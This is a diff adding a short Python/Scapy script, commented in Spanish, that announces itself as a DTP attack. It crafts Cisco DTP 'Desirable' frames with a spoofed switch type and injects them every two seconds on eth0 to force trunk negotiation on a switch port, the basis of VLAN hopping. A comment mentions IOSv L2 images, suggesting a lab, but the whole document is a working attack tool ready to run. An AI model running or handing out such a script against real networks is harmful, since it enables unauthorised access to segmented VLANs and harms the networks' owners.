@@ -1,0 +1,38 @@
+#!/usr/bin/env python3
+from scapy.all import *
+import time
+
+# Cargar el módulo DTP de Scapy
+load_contrib('dtp')
+
+def dtp_agresivo(interface):
+    print(f"[*] Lanzando ataque DTP en {interface}...")
+    
+    dtp_mac = "01:00:0c:cc:cc:cc"
+    my_mac = get_if_hwaddr(interface)
+
+    # Construimos el paquete con un DTPType distinto (0xa5) que suele 
+    # tener mejor tasa de éxito en imágenes IOSv L2
+    pkt = Dot3(dst=dtp_mac, src=my_mac) / \
+          LLC(dsap=0xaa, ssap=0xaa, ctrl=3) / \
+          SNAP(OUI=0x00000c, code=0x2004) / \
+          DTP(tlvlist=[
+              DTPDomain(domain=b'\x00'), 
+              DTPStatus(status=b'\x03'), # 0x03 = Desirable
+              DTPType(dtptype=b'\xa5'),  # Simulando otro modelo de switch
+              DTPNeighbor(neighbor=my_mac)
+          ])
+
+    print("[*] Presiona Ctrl+C para detener el ataque.")
+    try:
+        while True:
+            # Enviamos el paquete cada 2 segundos para forzar y mantener la negociación
+            sendp(pkt, iface=interface, verbose=False)
+            print("[+] Paquete DTP 'Desirable' inyectado...")
+            time.sleep(2)
+    except KeyboardInterrupt:
+        print("\n[-] Ataque detenido.")
+
+if __name__ == "__main__":
+    # Interfaz de salida del atacante
+    dtp_agresivo("eth0")
